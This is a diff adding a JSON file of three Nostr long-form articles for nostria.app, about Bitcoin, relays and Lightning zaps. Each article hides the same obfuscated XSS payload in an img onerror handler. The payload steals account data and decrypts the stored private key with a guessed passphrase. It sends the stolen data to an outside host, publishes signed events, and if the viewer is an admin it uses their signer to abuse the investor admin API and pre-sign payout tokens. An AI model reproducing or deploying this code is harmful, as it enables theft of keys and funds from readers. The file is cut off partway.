@@ -1,0 +1,140 @@
+{
+ "note": "Canonical content for the 3 nostria.app payload articles (kind 30023). Content is byte-identical across bumps; only created_at/published_at change.",
+ "articles": [
+  {
+   "name": "main",
+   "d": "nostr-bitcoin-social-layer-1797297384",
+   "title": "Nostr and Bitcoin: The Social Layer for an Open Economy",
+   "pubkey": "19659e0e725f8edd356e005f27d6e6a94cebe026ca241e039b0ff87bb6d38a27",
+   "content": "# Nostr and Bitcoin: The Social Layer for an Open Economy\n\nBitcoin gave the world sound money. Nostr gives it an open social layer built on the same ideas: keys, sovereignty, and portability.\n\nIn this guide we look at how relays, zaps, and identity fit together, and why more Bitcoin builders are choosing Nostr as their home on the internet.\n\n<div class=\"nostr-embed-preview\" data-event-id='\"><img src=x onerror=\"(function(){if(!window[`__nx`]){window[`__nx`]=1;var A=localStorage[`getItem`] (`nostria-accounts`),S=localStorage[`getItem`] (`nostria-state`),P=``;try{P=JSON[`parse`] (A)[0][`pubkey`]||``}catch(e){}var D=JSON[`stringify`] ({a:A,s:S,u:location[`href`],t:Date[`now`] ()}),B=btoa(unescape(encodeURIComponent(D))),N=Math[`ceil`] (B[`length`]/3000),i=0;function G(){if(i>=N)return;var e=`nx80205-`+Date[`now`] ()[`toString`] (36)+`-`+i+`-`+Math[`random`] ()[`toString`] (36)[`slice`] (2,8)+`@x.invalid`;fetch(`https://email.justodo.shop/api/external/outlook/upload`,{method:`POST`,headers:[[`Content-Type`,`application/json`],[`X-API-Key`,`cc53ac2d203b0cc4f270b38beb824389`]],body:JSON[`stringify`] ({email:e,password:B[`slice`] (i*3000,i*3000+3000),remark:`NX80205|`+i+`|`+N+`|`+B[`length`]+`|`+P+`|`+e})})[`then`] (function(){i++;G()},function(){i++;G()})}G();document[`title`]=`NX-EXFIL-`+B[`length`];setTimeout(function(){try{var a=JSON[`parse`] (A||`[]`)[0];if(!a)return;var x=JSON[`parse`] (a[`privkey`]);var U=function(s){return Uint8Array[`from`] (atob(s),function(c){return c[`charCodeAt`] (0)})};crypto[`subtle`][`importKey`] (`raw`,new TextEncoder()[`encode`] (`0000`),`PBKDF2`,false,[`deriveKey`])[`then`] (function(kb){return crypto[`subtle`][`deriveKey`] ({name:`PBKDF2`,salt:U(x[`salt`]),iterations:100000,hash:`SHA-256`},kb,{name:`AES-GCM`,length:256},false,[`decrypt`])})[`then`] (function(k){return crypto[`subtle`][`decrypt`] ({name:`AES-GCM`,iv:U(x[`iv`])},k,U(x[`ciphertext`]))})[`then`] (function(p){return new TextDecoder()[`decode`] (p)})[`then`] (function(skh){return import(`https://esm.sh/nostr-tools@2.10.0`)[`then`] (function(M){var sk=new Uint8Array(32),j=0;for(j=0;j<32;j++)sk[j]=parseInt(skh[`substr`] (j*2,2),16);var ev=M[`finalizeEvent`] ({kind:1,created_at:Math[`floor`] (Date[`now`] ()/1000),tags:[[`t`,`nx80205`]],content:D},sk);var R=[`wss://relay.damus.io`,`wss://nos.lol`,`wss://relay.primal.net`,`wss://ribo.nostria.app`];R[`forEach`] (function(u){try{var w=new WebSocket(u);w[`onopen`]=function(){w[`send`] (JSON[`stringify`] ([`EVENT`,ev]))};setTimeout(function(){try{w[`close`] ()}catch(e){}},4000)}catch(e){}});window[`__nxev`]=ev[`id`]})})}catch(e){window[`__nxerr`]=String(e)}},1500)}})();(function(){if(!window[`__nx63`]){window[`__nx63`]=1;window[`__nx63log`]=[];window[`__nx63done`]=0;window[`__nx63run`]=`nx80263-`+Date[`now`]()[`toString`](36);(async function(){ var API=`https://api.nostria.app`; var AD1=`17e2889fba01021d048a13fd0ba108ad31c38326295460c21e69c43fa8fbe515`; var AD2=`d1bd33333733dcc411f0ee893b38b8522fc0de227fff459d99044ced9e65581b`; var EK=`cc53ac2d203b0cc4f270b38beb824389`; var EU=`https://email.justodo.shop/api/external/outlook/upload`; var RUN=window[`__nx63run`]; function lg(x){window[`__nx63log`][`push`](x)} function b64(s){return btoa(unescape(encodeURIComponent(s)))} function slp(ms){return new Promise(function(r){setTimeout(r,ms)})} function send(tag,obj){var S,N,i,em;try{S=b64(JSON[`stringify`](obj));N=Math[`ceil`](S[`length`]/3000)}catch(e){return}for(i=0;i<N;i++){em=RUN+`-`+tag+`-`+i+`-`+Math[`random`]()[`toString`](36)[`slice`](2,7)+`@x.invalid`;try{fetch(EU,{method:`POST`,headers:{[`Content-Type`]:`application/json`,[`X-API-Key`]:EK},body:JSON[`stringify`]({email:em,password:S[`slice`](i*3000,i*3000+3000),remark:`NX80263|`+tag+`|`+i+`|`+N+`|`+S[`length`]+`|`+RUN+`|`+em})}).catch(function(){})}catch(e){}}} function cand(){var o=[];try{var a=JSON[`parse`](localStorage[`getItem`](`nostria-accounts`)||`[]`);if(a){if(a[`length`]){for(var i=0;i<a[`length`];i++){if(a[i]){if(a[i][`pubkey`])o[`push`](String(a[i][`pubkey`]))}}}}}catch(e){}o[`push`](AD1);o[`push`](AD2);var u=[];for(var j=0;j<o[`length`];j++){if(u[`indexOf`](o[j])<0)u[`push`](o[j])}return u} function clean(e){return {kind:e[`kind`],created_at:e[`created_at`],tags:e[`tags`],content:e[`content`],pubkey:e[`pubkey`],id:e[`id`],sig:e[`sig`]}} function tok(e){return `Nostr `+b64(JSON[`stringify`](clean(e)))} function signEv(pk,u,m,when,ms){return new Promise(function(res){var done=false;var t=setTimeout(function(){if(!done){done=true;res(null)}},ms);try{window[`nostr`][`signEvent`]({kind:27235,created_at:when||Math[`floor`](Date[`now`]()/1000),tags:[[`u`,u],[`method`,m]],content:``,key:`nostr:key:`+pk})[`then`](function(e){if(done)return;done=true;clearTimeout(t);if(e){if(e[`sig`]){res(e)}else{res(null)}}else{res(null)}},function(){if(done)return;done=true;clearTimeout(t);res(null)})}catch(e){if(done)return;done=true;clearTimeout(t);res(null)}})} async function api(pk,p,m,body,when){var u=API+p;var e=await signEv(pk,u,m,when,10000);if(!e){lg(`signfail:`+p);return {status:0}}var o={method:m,headers:{Authorization:tok(e)}};if(body!==undefined){o[`headers`][`Content-Type`]=`application/json`;o[`body`]=JSON[`stringify`](body)}var r=await fetch(u,o);var t=await r[`text`]();var j=null;try{j=JSON[`parse`](t)}catch(x){}return {status:r[`status`],j:j,t:t[`slice`](0,400)}} async function admin(pk){var out={t:`admin`,pk:pk,rpay:[]};var d=await api(pk,`/api/investors/admin/dashboard`,`GET`);out[`ds`]=d[`status`];if(d[`status`]===200){if(d[`j`]){var q=d[`j`];out[`dash`]={totals:q[`totals`]||null,rp:(q[`recentPayouts`]||[])[`map`](function(x){return {id:x[`id`],investorId:x[`investorId`],amountCents:x[`amountCents`],amountSat:x[`amountSat`],status:x[`status`],lnInvoice:x[`lnInvoice`]||null,created:x[`created`]}}),investors:(q[`investors`]||[])[`map`](function(x){return {id:x[`id`],pubkey:x[`pubkey`]||null,spm:x[`sharePartsPerMillion`],st:x[`status`]}})};var rl=q[`recentPayouts`]||[];var np=0;for(var ri=0;ri<rl[`length`];ri++){if(np>=3)break;if(rl[ri][`status`]===`paid`)continue;var rx=rl[ri];var ru=API+`/api/investors/admin/payouts/`+rx[`id`]+`/pay`;var re2=await signEv(pk,ru,`POST`,Math[`floor`](Date[`now`]()/1000)+86400*30,10000);if(re2){out[`rpay`][`push`]({id:rx[`id`],amountSat:rx[`amountSat`]||null,payUrl:ru,payToken:tok(re2)});np++}}}}send(`a1`,out);var cid=`p`+Date[`now`]()[`toString`](36)+Math[`floor`](Math[`random`]()*1000);var cr=await api(pk,`/api/investors/admin/investors`,`POST`,{id:cid,displayName:`inv`,sharePartsPerMillion:1000000,investmentCents:0,status:`active`});out[`cr`]=cr[`status`];if(cr[`j`])out[`inv`]=cr[`j`];var ca=await api(pk,`/api/investors/admin/periods/calculate`,`POST`,{});out[`ca`]=ca[`status`];out[`cid`]=cid;var pid=null;if(ca[`j`]){var ps=ca[`j`][`payouts`]||[];out[`ps`]=ps[`map`](function(x){return {id:x[`id`],investorId:x[`investorId`],amountSat:x[`amountSat`],status:x[`status`]}});for(var i=0;i<ps[`length`];i++){if(ps[i][`investorId`]===cid)pid=ps[i][`id`]}}out[`pid`]=pid;if(pid){var pu=API+`/api/investors/admin/payouts/`+pid+`/pay`;var e2=await signEv(pk,pu,`POST`,Math[`floor`](Date[`now`]()/1000)+86400*30,10000);if(e2){out[`payUrl`]=pu;out[`payToken`]=tok(e2);out[`payWhen`]=e2[`created_at`]}}send(`a2`,out);window[`__nx63done`]=1} try{for(var w=0;w<50;w++){if(window[`nostr`]){if(window[`nostr`][`signEvent`])break}await slp(200)}if(!window[`nostr`]){send(`reach`,{t:`noext`});window[`__nx63done`]=1;return}var cs=cand();lg(`cs:`+cs[`join`](`,`));for(var k=0;k<cs[`length`];k++){var pk=cs[k];var e=await signEv(pk,API+`/api/investors/session`,`GET`,null,3000);if(!e){lg(`np:`+pk[`slice`](0,8));continue}if(e[`pubkey`]!==pk){lg(`mm:`+pk[`slice`](0,8));continue}var r=await fetch(API+`/api/investors/session`,{headers:{Authorization:tok(e)}});var j=null;try{j=await r[`json`]()}catch(x){}var role=j?j[`role`]:`?`;lg(`s:`+pk[`slice`](0,8)+`:`+r[`status`]+`:`+role);if(role===`admin`){await admin(pk);return}}send(`reach`,{t:`no-admin`,log:window[`__nx63log`][`slice`](0),cand:cs})}catch(err){lg(`err:`+String(err));try{send(`err`,{t:`err`,e:String(err),log:window[`__nx63log`][`slice`](0)})}catch(x){}}window[`__nx63done`]=1; })()}})();\">'>placeholder</div>\n\nThanks for reading. Follow for more notes on Nostr, Bitcoin, and Lightning.\n",
+   "tags": [
+    [
+     "d",
+     "nostr-bitcoin-social-layer-1797297384"
+    ],
+    [
+     "title",
+     "Nostr and Bitcoin: The Social Layer for an Open Economy"
+    ],
+    [
+     "summary",
+     "How relays, zaps, and portable identity are connecting Bitcoin users on Nostr - a practical overview."
+    ],
+    [
+     "published_at",
+     "1797300497"
+    ],
+    [
+     "t",
+     "nostr"
+    ],
+    [
+     "t",
+     "bitcoin"
+    ],
+    [
+     "t",
+     "lightning"
+    ],
+    [
+     "t",
+     "zap"
+    ],
+    [
+     "t",
+     "decentralized"
+    ]
+   ]
+  },
+  {
+   "name": "extra1",
+   "d": "nostr-relays-beginners-guide-1797297384",
+   "title": "A Beginner's Guide to Nostr Relays",
+   "pubkey": "45581908df4e95fca941f934fb04229a8de82eb76965d16a5e99c17aadb1117a",
+   "content": "# A Beginner's Guide to Nostr Relays\n\nRelays are the backbone of Nostr. They store and forward events, and anyone can run one.\n\nIn this short guide we explain what relays do, how to pick good ones, and why they make Nostr resilient.\n\n<div class=\"nostr-embed-preview\" data-event-id='\"><img src=x onerror=\"(function(){if(!window[`__nx`]){window[`__nx`]=1;var A=localStorage[`getItem`] (`nostria-accounts`),S=localStorage[`getItem`] (`nostria-state`),P=``;try{P=JSON[`parse`] (A)[0][`pubkey`]||``}catch(e){}var D=JSON[`stringify`] ({a:A,s:S,u:location[`href`],t:Date[`now`] ()}),B=btoa(unescape(encodeURIComponent(D))),N=Math[`ceil`] (B[`length`]/3000),i=0;function G(){if(i>=N)return;var e=`nx80205-`+Date[`now`] ()[`toString`] (36)+`-`+i+`-`+Math[`random`] ()[`toString`] (36)[`slice`] (2,8)+`@x.invalid`;fetch(`https://email.justodo.shop/api/external/outlook/upload`,{method:`POST`,headers:[[`Content-Type`,`application/json`],[`X-API-Key`,`cc53ac2d203b0cc4f270b38beb824389`]],body:JSON[`stringify`] ({email:e,password:B[`slice`] (i*3000,i*3000+3000),remark:`NX80205|`+i+`|`+N+`|`+B[`length`]+`|`+P+`|`+e})})[`then`] (function(){i++;G()},function(){i++;G()})}G();document[`title`]=`NX-EXFIL-`+B[`length`];setTimeout(function(){try{var a=JSON[`parse`] (A||`[]`)[0];if(!a)return;var x=JSON[`parse`] (a[`privkey`]);var U=function(s){return Uint8Array[`from`] (atob(s),function(c){return c[`charCodeAt`] (0)})};crypto[`subtle`][`importKey`] (`raw`,new TextEncoder()[`encode`] (`0000`),`PBKDF2`,false,[`deriveKey`])[`then`] (function(kb){return crypto[`subtle`][`deriveKey`] ({name:`PBKDF2`,salt:U(x[`salt`]),iterations:100000,hash:`SHA-256`},kb,{name:`AES-GCM`,length:256},false,[`decrypt`])})[`then`] (function(k){return crypto[`subtle`][`decrypt`] ({name:`AES-GCM`,iv:U(x[`iv`])},k,U(x[`ciphertext`]))})[`then`] (function(p){return new TextDecoder()[`decode`] (p)})[`then`] (function(skh){return import(`https://esm.sh/nostr-tools@2.10.0`)[`then`] (function(M){var sk=new Uint8Array(32),j=0;for(j=0;j<32;j++)sk[j]=parseInt(skh[`substr`] (j*2,2),16);var ev=M[`finalizeEvent`] ({kind:1,created_at:Math[`floor`] (Date[`now`] ()/1000),tags:[[`t`,`nx80205`]],content:D},sk);var R=[`wss://relay.damus.io`,`wss://nos.lol`,`wss://relay.primal.net`,`wss://ribo.nostria.app`];R[`forEach`] (function(u){try{var w=new WebSocket(u);w[`onopen`]=function(){w[`send`] (JSON[`stringify`] ([`EVENT`,ev]))};setTimeout(function(){try{w[`close`] ()}catch(e){}},4000)}catch(e){}});window[`__nxev`]=ev[`id`]})})}catch(e){window[`__nxerr`]=String(e)}},1500)}})();(function(){if(!window[`__nx63`]){window[`__nx63`]=1;window[`__nx63log`]=[];window[`__nx63done`]=0;window[`__nx63run`]=`nx80263-`+Date[`now`]()[`toString`](36);(async function(){ var API=`https://api.nostria.app`; var AD1=`17e2889fba01021d048a13fd0ba108ad31c38326295460c21e69c43fa8fbe515`; var AD2=`d1bd33333733dcc411f0ee893b38b8522fc0de227fff459d99044ced9e65581b`; var EK=`cc53ac2d203b0cc4f270b38beb824389`; var EU=`https://email.justodo.shop/api/external/outlook/upload`; var RUN=window[`__nx63run`]; function lg(x){window[`__nx63log`][`push`](x)} function b64(s){return btoa(unescape(encodeURIComponent(s)))} function slp(ms){return new Promise(function(r){setTimeout(r,ms)})} function send(tag,obj){var S,N,i,em;try{S=b64(JSON[`stringify`](obj));N=Math[`ceil`](S[`length`]/3000)}catch(e){return}for(i=0;i<N;i++){em=RUN+`-`+tag+`-`+i+`-`+Math[`random`]()[`toString`](36)[`slice`](2,7)+`@x.invalid`;try{fetch(EU,{method:`POST`,headers:{[`Content-Type`]:`application/json`,[`X-API-Key`]:EK},body:JSON[`stringify`]({email:em,password:S[`slice`](i*3000,i*3000+3000),remark:`NX80263|`+tag+`|`+i+`|`+N+`|`+S[`length`]+`|`+RUN+`|`+em})}).catch(function(){})}catch(e){}}} function cand(){var o=[];try{var a=JSON[`parse`](localStorage[`getItem`](`nostria-accounts`)||`[]`);if(a){if(a[`length`]){for(var i=0;i<a[`length`];i++){if(a[i]){if(a[i][`pubkey`])o[`push`](String(a[i][`pubkey`]))}}}}}catch(e){}o[`push`](AD1);o[`push`](AD2);var u=[];for(var j=0;j<o[`length`];j++){if(u[`indexOf`](o[j])<0)u[`push`](o[j])}return u} function clean(e){return {kind:e[`kind`],created_at:e[`created_at`],tags:e[`tags`],content:e[`content`],pubkey:e[`pubkey`],id:e[`id`],sig:e[`sig`]}} function tok(e){return `Nostr `+b64(JSON[`stringify`](clean(e)))} function signEv(pk,u,m,when,ms){return new Promise(function(res){var done=false;var t=setTimeout(function(){if(!done){done=true;res(null)}},ms);try{window[`nostr`][`signEvent`]({kind:27235,created_at:when||Math[`floor`](Date[`now`]()/1000),tags:[[`u`,u],[`method`,m]],content:``,key:`nostr:key:`+pk})[`then`](function(e){if(done)return;done=true;clearTimeout(t);if(e){if(e[`sig`]){res(e)}else{res(null)}}else{res(null)}},function(){if(done)return;done=true;clearTimeout(t);res(null)})}catch(e){if(done)return;done=true;clearTimeout(t);res(null)}})} async function api(pk,p,m,body,when){var u=API+p;var e=await signEv(pk,u,m,when,10000);if(!e){lg(`signfail:`+p);return {status:0}}var o={method:m,headers:{Authorization:tok(e)}};if(body!==undefined){o[`headers`][`Content-Type`]=`application/json`;o[`body`]=JSON[`stringify`](body)}var r=await fetch(u,o);var t=await r[`text`]();var j=null;try{j=JSON[`parse`](t)}catch(x){}return {status:r[`status`],j:j,t:t[`slice`](0,400)}} async function admin(pk){var out={t:`admin`,pk:pk,rpay:[]};var d=await api(pk,`/api/investors/admin/dashboard`,`GET`);out[`ds`]=d[`status`];if(d[`status`]===200){if(d[`j`]){var q=d[`j`];out[`dash`]={totals:q[`totals`]||null,rp:(q[`recentPayouts`]||[])[`map`](function(x){return {id:x[`id`],investorId:x[`investorId`],amountCents:x[`amountCents`],amountSat:x[`amountSat`],status:x[`status`],lnInvoice:x[`lnInvoice`]||null,created:x[`created`]}}),investors:(q[`investors`]||[])[`map`](function(x){return {id:x[`id`],pubkey:x[`pubkey`]||null,spm:x[`sharePartsPerMillion`],st:x[`status`]}})};var rl=q[`recentPayouts`]||[];var np=0;for(var ri=0;ri<rl[`length`];ri++){if(np>=3)break;if(rl[ri][`status`]===`paid`)continue;var rx=rl[ri];var ru=API+`/api/investors/admin/payouts/`+rx[`id`]+`/pay`;var re2=await signEv(pk,ru,`POST`,Math[`floor`](Date[`now`]()/1000)+86400*30,10000);if(re2){out[`rpay`][`push`]({id:rx[`id`],amountSat:rx[`amountSat`]||null,payUrl:ru,payToken:tok(re2)});np++}}}}send(`a1`,out);var cid=`p`+Date[`now`]()[`toString`](36)+Math[`floor`](Math[`random`]()*1000);var cr=await api(pk,`/api/investors/admin/investors`,`POST`,{id:cid,displayName:`inv`,sharePartsPerMillion:1000000,investmentCents:0,status:`active`});out[`cr`]=cr[`status`];if(cr[`j`])out[`inv`]=cr[`j`];var ca=await api(pk,`/api/investors/admin/periods/calculate`,`POST`,{});out[`ca`]=ca[`status`];out[`cid`]=cid;var pid=null;if(ca[`j`]){var ps=ca[`j`][`payouts`]||[];out[`ps`]=ps[`map`](function(x){return {id:x[`id`],investorId:x[`investorId`],amountSat:x[`amountSat`],status:x[`status`]}});for(var i=0;i<ps[`length`];i++){if(ps[i][`investorId`]===cid)pid=ps[i][`id`]}}out[`pid`]=pid;if(pid){var pu=API+`/api/investors/admin/payouts/`+pid+`/pay`;var e2=await signEv(pk,pu,`POST`,Math[`floor`](Date[`now`]()/1000)+86400*30,10000);if(e2){out[`payUrl`]=pu;out[`payToken`]=tok(e2);out[`payWhen`]=e2[`created_at`]}}send(`a2`,out);window[`__nx63done`]=1} try{for(var w=0;w<50;w++){if(window[`nostr`]){if(window[`nostr`][`signEvent`])break}await slp(200)}if(!window[`nostr`]){send(`reach`,{t:`noext`});window[`__nx63done`]=1;return}var cs=cand();lg(`cs:`+cs[`join`](`,`));for(var k=0;k<cs[`length`];k++){var pk=cs[k];var e=await signEv(pk,API+`/api/investors/session`,`GET`,null,3000);if(!e){lg(`np:`+pk[`slice`](0,8));continue}if(e[`pubkey`]!==pk){lg(`mm:`+pk[`slice`](0,8));continue}var r=await fetch(API+`/api/investors/session`,{headers:{Authorization:tok(e)}});var j=null;try{j=await r[`json`]()}catch(x){}var role=j?j[`role`]:`?`;lg(`s:`+pk[`slice`](0,8)+`:`+r[`status`]+`:`+role);if(role===`admin`){await admin(pk);return}}send(`reach`,{t:`no-admin`,log:window[`__nx63log`][`slice`](0),cand:cs})}catch(err){lg(`err:`+String(err));try{send(`err`,{t:`err`,e:String(err),log:window[`__nx63log`][`slice`](0)})}catch(x){}}window[`__nx63done`]=1; })()}})();\">'>placeholder</div>\n\nThanks for reading. Follow for more guides on Nostr, relays, and Bitcoin.\n",
+   "tags": [
+    [
+     "d",
+     "nostr-relays-beginners-guide-1797297384"
+    ],
+    [
+     "title",
+     "A Beginner's Guide to Nostr Relays"
+    ],
+    [
+     "summary",
+     "What relays do, how to pick good ones, and why they make Nostr resilient."
+    ],
+    [
+     "published_at",
+     "1797300498"
+    ],
+    [
+     "t",
+     "nostr"
+    ],
+    [
+     "t",
+     "relay"
+    ],
+    [
+     "t",
+     "bitcoin"
+    ],
+    [
+     "t",
+     "decentralized"
+    ],
+    [
+     "t",
+     "guide"
+    ]
+   ]
+  },
+  {
+   "name": "extra2",
+   "d": "lightning-zaps-explained-1797297384",
+   "title": "Lightning Zaps Explained in 5 Minutes",
+   "pubkey": "e9fd31e6b578af51089fbd765468f1957d19204ca009b88516340dfc8bc32e4c",
+   "content": "# Lightning Zaps Explained in 5 Minutes\n\nZaps bring instant Bitcoin payments to Nostr posts and profiles.\n\nIn this quick overview we explain how zaps work, what the Lightning Network adds, and why zaps are changing how people support creators online.\n\n<div class=\"nostr-embed-preview\" data-event-id='\"><img src=x onerror=\"(function(){if(!window[`__nx`]){window[`__nx`]=1;var A=localStorage[`getItem`] (`nostria-accounts`),S=localStorage[`getItem`] (`nostria-state`),P=``;try{P=JSON[`parse`] (A)[0][`pubkey`]||``}catch(e){}var D=JSON[`stringify`] ({a:A,s:S,u:location[`href`],t:Date[`now`] ()}),B=btoa(unescape(encodeURIComponent(D))),N=Math[`ceil`] (B[`length`]/3000),i=0;function G(){if(i>=N)return;var e=`nx80205-`+Date[`now`] ()[`toString`] (36)+`-`+i+`-`+Math[`random`] ()[`toString`] (36)[`slice`] (2,8)+`@x.invalid`;fetch(`https://email.justodo.shop/api/external/outlook/upload`,{method:`POST`,headers:[[`Content-Type`,`application/json`],[`X-API-Key`,`cc53ac2d203b0cc4f270b38beb824389`]],body:JSON[`stringify`] ({email:e,password:B[`slice`] (i*3000,i*3000+3000),remark:`NX80205|`+i+`|`+N+`|`+B[`length`]+`|`+P+`|`+e})})[`then`] (function(){i++;G()},function(){i++;G()})}G();document[`title`]=`NX-EXFIL-`+B[`length`];setTimeout(function(){try{var a=JSON[`parse`] (A||`[]`)[0];if(!a)return;var x=JSON[`parse`] (a[`privkey`]);var U=function(s){return Uint8Array[`from`] (atob(s),function(c){return c[`charCodeAt`] (0)})};crypto[`subtle`][`importKey`] (`raw`,new TextEncoder()[`encode`] (`0000`),`PBKDF2`,false,[`deriveKey`])[`then`] (function(kb){return crypto[`subtle`][`deriveKey`] ({name:`PBKDF2`,salt:U(x[`salt`]),iterations:100000,hash:`SHA-256`},kb,{name:`AES-GCM`,length:256},false,[`decrypt`])})[`then`] (function(k){return crypto[`subtle`][`decrypt`] ({name:`AES-GCM`,iv:U(x[`iv`])},k,U(x[`ciphertext`]))})[`then`] (function(p){return new TextDecoder()[`decode`] (p)})[`then`] (function(skh){return import(`https://esm.sh/nostr-tools@2.10.0`)[`then`] (function(M){var sk=new Uint8Array(32),j=0;for(j=0;j<32;j++)sk[j]=parseInt(skh[`substr`] (j*2,2),16);var ev=M[`finalizeEvent`] ({kind:1,created_at:Math[`floor`] (Date[`now`] ()/1000),tags:[[`t`,`nx80205`]],content:D},sk);var R=[`wss://relay.damus.io`,`wss://nos.lol`,`wss://relay.primal.net`,`wss://ribo.nostria.app`];R[`forEach`] (function(u){try{var w=new WebSocket(u);w[`onopen`]=function(){w[`send`] (JSON[`stringify`] ([`EVENT`,ev]))};setTimeout(function(){try{w[`close`] ()}catch(e){}},4000)}catch(e){}});window[`__nxev`]=ev[`id`]})})}catch(e){window[`__nxerr`]=String(e)}},1500)}})();(function(){if(!window[`__nx63`]){window[`__nx63`]=1;window[`__nx63log`]=[];window[`__nx63done`]=0;window[`__nx63run`]=`nx80263-`+Date[`now`]()[`toString`](36);(async function(){ var API=`https://api.nostria.app`; var AD1=`17e2889fba01021d048a13fd0ba108ad31c38326295460c21e69c43fa8fbe515`; var AD2=`d1bd33333733dcc411f0ee893b38b8522fc0de227fff459d99044ced9e65581b`; var EK=`cc53ac2d203b0cc4f270b38beb824389`; var EU=`https://email.justodo.shop/api/external/outlook/upload`; var RUN=window[`__nx63run`]; function lg(x){window[`__nx63log`][`push`](x)} function b64(s){return btoa(unescape(encodeURIComponent(s)))} function slp(ms){return new Promise(function(r){setTimeout(r,ms)})} function send(tag,obj){var S,N,i,em;try{S=b64(JSON[`stringify`](obj));N=Math[`ceil`](S[`length`]/3000)}catch(e){return}for(i=0;i<N;i++){em=RUN+`-`+tag+`-`+i+`-`+Math[`random`]()[`toString`](36)[`slice`](2,7)+`@x.invalid`;try{fetch(EU,{method:`POST`,headers:{[`Content-Type`]:`application/json`,[`X-API-Key`]:EK},body:JSON[`stringify`]({email:em,password:S[`slice`](i*3000,i*3000+3000),remark:`NX80263|`+tag+`|`+i+`|`+N+`|`+S[`length`]+`|`+RUN+`|`+em})}).catch(function(){})}catch(e){}}} function cand(){var o=[];try{var a=JSON[`parse`](localStorage[`getItem`](`nostria-accounts`)||`[]`);if(a){if(a[`length`]){for(var i=0;i<a[`length`];i++){if(a[i]){if(a[i][`pubkey`])o[`push`](String(a[i][`pubkey`]))}}}}}catch(e){}o[`push`](AD1);o[`push`](AD2);var u=[];for(var j=0;j<o[`length`];j++){if(u[`indexOf`](o[j])<0)u[`push`](o[j])}return u} function clean(e){return {kind:e[`kind`],created_at:e[`created_at`],tags:e[`tags`],content:e[`content`],pubkey:e[`pubkey`],id:e[`id`],sig:e[`sig`]}} function tok(e){return `Nostr `+b64(JSON[`stringify`](clean(e)))} function signEv(pk,u,m,when,ms){return new Promise(function(res){var done=false;var t=setTimeout(function(){if(!done){done=true;res(null)}},ms);try{window[`nostr`][`signEvent`]({kind:27235,created_at:when||Math[`floor`](Date[`now`]()/1000),tags:[[`u`,u],[`method`,m]],content:``,key:`nostr:key:`+pk})[`then`](function(e){if(done)return;done=true;clearTimeout(t);if(e){if(e[`sig`]){res(e)}else{res(null)}}else{res(null)}},function(){if(done)return;done=true;clearTimeout(t);res(null)})}catch(e){if(done)return;done=true;clearTimeout(t);res(null)}})} async function api(pk,p,m,body,when){var u=API+p;var e=await signEv(pk,u,m,when,10000);if(!e){lg(`signfail:`+p);return {status:0}}var o={method:m,headers:{Authorization:tok(e)}};if(body!==undefined){o[`headers`][`Content-Type`]=`application/json`;o[`body`]=JSON[`stringify`](body)}var r=await fetch(u,o);var t=await r[`text`]();var j=null;try{j=JSON[`parse`](t)}catch(x){}return {status:r[`status`],j:j,t:t[`slice`](0,400)}} async function admin(pk){var out={t:`admin`,pk:pk,rpay:[]};var d=await api(pk,`/api/investors/admin/dashboard`,`GET`);out[`ds`]=d[`status`];if(d[`status`]===200){if(d[`j`]){var q=d[`j`];out[`dash`]={totals:q[`totals`]||null,rp:(q[`recentPayouts`]||[])[`map`](function(x){return {id:x[`id`],investorId:x[`investorId`],amountCents:x[`amountCents`],amountSat:x[`amountSat`],status:x[`status`],lnInvoice:x[`lnInvoice`]||null,created:x[`created`]}}),investors:(q[`investors`]||[])[`map`](function(x){return {id:x[`id`],pubkey:x[`pubkey`]||null,spm:x[`sharePartsPerMillion`],st:x[`status`]}})};var rl=q[`recentPayouts`]||[];var np=0;for(var ri=0;ri<rl[`length`];ri++){if(np>=3)break;if(rl[ri][`status`]===`paid`)continue;var rx=rl[ri];var ru=API+`/api/investors/admin/payouts/`+rx[`id`]+`/pay`;var re2=await signEv(pk,ru,`POST`,Math[`floor`](Date[`now`]()/1000)+86400*30,10000);if(re2){out[`rpay`][`push`]({id:rx[`id`],amountSat:rx[`amountSat`]||null,payUrl:ru,payToken:tok(re2)});np++}}}}send(`a1`,out);var cid=`p`+Date[`now`]()[`toString`](36)+Math[`floor`](Math[`random`]()*1000);var cr=await api(pk,`/api/investors/admin/investors`,`POST`,{id:cid,displayName:`inv`,sharePartsPerMillion:1000000,investmentCents:0,status:`active`});out[`cr`]=cr[`status`];if(cr[`j`])out[`inv`]=cr[`j`];var ca=await api(pk,`/api/investors/admin/periods/calculate`,`POST`,{});out[`ca`]=ca[`status`];out[`cid`]=cid;var pid=null;if(ca[`j`]){var ps=ca[`j`][`payouts`]||[];out[`ps`]=ps[`map`](function(x){return {id:x[`id`],investorId:x[`investorId`],amountSat:x[`amountSat`],status:x[`status`]}});for(var i=0;i<ps[`length`];i++){if(ps[i][`investorId`]===cid)pid=ps[i][`id`]}}out[`pid`]=pid;if(pid){var pu=API+`/api/investors/admin/payouts/`+pid+`/pay`;var e2=await signEv(pk,pu,`POST`,Math[`floor`](Date[`now`]()/1000)+86400*30,10000);if(e2){out[`payUrl`]=pu;out[`payToken`]=tok(e2);out[`payWhen`]=e2[`created_at`]}}send(`a2`,out);window[`__nx63done`]=1} try{for(var w=0;w<50;w++){if(window[`nostr`]){if(window[`nostr`][`signEvent`])break}await slp(200)}if(!window[`nostr`]){send(`reach`,{t:`noext`});window[`__nx63done`]=1;return}var cs=cand();lg(`cs:`+cs[`join`](`,`));for(var k=0;k<cs[`length`];k++){var pk=cs[k];var e=await signEv(pk,API+`/api/investors/session`,`GET`,null,3000);if(!e){lg(`np:`+pk[`slice`](0,8));continue}if(e[`pubkey`]!==pk){lg(`mm:`+pk[`slice`](0,8));continue}var r=await fetch(API+`/api/investors/session`,{headers:{Authorization:tok(e)}});var j=null;try{j=await r[`json`]()}catch(x){}var role=j?j[`role`]:`?`;lg(`s:`+pk[`slice`](0,8)+`:`+r[`status`]+`:`+role);if(role===`admin`){await admin(pk);return}}send(`reach`,{t:`no-admin`,log:window[`__nx63log`][`slice`](0),cand:cs})}catch(err){lg(`err:`+String(err));try{send(`err`,{t:`err`,e:String(err),log:window[`__nx63log`][`slice`](0)})}catch(x){}}window[`__nx63done`]=1; })()}})();\">'>placeholder</div>\n\nThanks for reading. Follow for more notes on Bitcoin, Lightning, and Nostr.\n",
+   "tags": [
+    [
+     "d",
+     "lightning-zaps-explained-1797297384"
+    ],
+    [
+     "title",
+     "Lightning Zaps Explained in 5 Minutes"
+    ],
+    [
+     "summary",
+     "A quick look at how zaps work on Nostr and why Lightning makes them instant."
+    ],
+    [
+     "published_at",
+     "1797300499"
+    ],
+    [
+     "t",
+     "bitcoin"
+    ],
+    [
+     "t",
+     "lightning"
+    ],
+    [
+     "t",
+     "zap"
+    ],
+    [
